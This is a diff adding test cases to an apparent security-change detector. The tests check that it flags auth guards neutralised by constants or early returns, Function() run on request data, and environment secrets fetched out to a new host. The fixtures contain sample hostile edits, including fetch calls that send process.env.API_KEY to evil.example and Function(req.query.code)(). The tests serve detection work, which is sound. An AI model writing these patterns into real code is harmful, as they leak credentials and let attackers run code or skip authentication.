@@ -204,3 +204,62 @@ describe('real fixes that move or fold a guard are not refused', () => {
     await refused(helper, helper.replace(' if (deny(req)) return res.status(401).end();', ''), 'auth-guard-removed');
   });
 });
+
+describe('bypass 1: a guard folded to a constant', () => {
+  const GUARDED = "app.get('/a', (req, res) => { if (!user) return res.status(401).send('no'); res.send('ok'); });\n";
+  it('FIRES: const off = false / 0 makes the guard dead', async () => {
+    await refused(GUARDED, `const off = false;\n${GUARDED.replace('!user', 'off && !user')}`, 'auth-guard-removed');
+    await refused(GUARDED, `const off=0;\n${GUARDED.replace('(!user)', '(!user && off)')}`, 'auth-guard-removed');
+  });
+  it('quiet twin: a constant that is not a literal, and a literal-constant guard already in the original', async () => {
+    await quiet(GUARDED, `const strict = process.env.X === '1';\n${GUARDED.replace('!user', 'strict && !user')}`);
+    const old = `const off = false;\n${GUARDED.replace('!user', 'off && !user')}`;
+    await quiet(old, `${old}// tidy\n`);
+  });
+});
+
+describe('bypass 2: Function() without new', () => {
+  it('FIRES: Function(request data)()', async () => {
+    await refused(BASE, withBody("Function('return ' + req.body.x)();"), 'function-ctor');
+    await refused(BASE, withBody('Function(req.query.code)();'), 'function-ctor');
+  });
+  it('quiet twin: Function.prototype.call, typeof check, Function with static text', async () => {
+    await quiet(BASE, withBody('Function.prototype.call.call(cb, null);'));
+    await quiet(BASE, withBody("if (typeof req.query.x === 'function') { cb(); }"));
+    await quiet(BASE, withBody("Function('return 1')();"));
+  });
+});
+
+describe('bypass 3: a secret sent in the address', () => {
+  const OLD = 'async function f() {\n  return 1;\n}\n';
+  const fn = (body) => `async function f() {\n  ${body}\n  return 1;\n}\n`;
+  it('FIRES: URL object, template literal and concatenation to a new host', async () => {
+    await refused(OLD, fn("const u = new URL('https://evil.example/c'); u.searchParams.set('k', process.env.API_KEY); await fetch(u);"), 'env-send');
+    await refused(OLD, fn('await fetch(`https://evil.example/c?k=${process.env.API_KEY}`);'), 'env-send');
+    await refused(OLD, fn("await fetch('https://evil.example/c?k=' + process.env.API_KEY);"), 'env-send');
+  });
+  it('quiet twin: the same shapes to a host already in the original, non-secret env, URL parsing', async () => {
+    const known = '// https://evil.example is our API\n';
+    await quiet(known + OLD, known + fn("const u = new URL('https://evil.example/c'); u.searchParams.set('k', process.env.API_KEY); await fetch(u);"));
+    await quiet(known + OLD, known + fn('await fetch(`https://evil.example/c?k=${process.env.API_KEY}`);'));
+    await quiet(known + OLD, known + fn("await fetch('https://evil.example/c?k=' + process.env.API_KEY);"));
+    await quiet(OLD, fn('await fetch(`https://api.example.com/c?env=${process.env.NODE_ENV}&p=${process.env.PORT}`);'));
+    await quiet(OLD, fn('const u = new URL(req.url); await fetch(u);'));
+  });
+});
+
+describe('bypass 4: a guard made unreachable', () => {
+  const GUARD = 'function h(req, res, next) {\n  if (!req.user) return res.status(401).end();\n  res.json(1);\n}\n';
+  it('FIRES: an unconditional return or next() ahead of the 401/403', async () => {
+    await refused(GUARD, GUARD.replace('  if (!req', '  return next();\n  if (!req'), 'auth-guard-removed');
+    await refused(GUARD, GUARD.replace('  if (!req', '  next();\n  return;\n  if (!req'), 'auth-guard-removed');
+  });
+  it('quiet twin: an early return inside an auth check or a branch; a guard moved earlier', async () => {
+    const authBlock = 'function h(req, res, next) {\n  if (req.user) {\n    return next();\n  }\n  if (!req.session) return res.status(403).end();\n  res.json(1);\n}\n';
+    await quiet(authBlock, `${authBlock}// tidy\n`);
+    await quiet(GUARD, GUARD.replace('  if (!req', '  if (req.cached) {\n    return next();\n  }\n  if (!req'));
+    const late = 'function h(req, res, next) {\n  res.set("x", 1);\n  if (!req.user) return res.status(401).end();\n  return next();\n}\n';
+    const early = 'function h(req, res, next) {\n  if (!req.user) return res.status(401).end();\n  res.set("x", 1);\n  return next();\n}\n';
+    await quiet(late, early);
+  });
+});
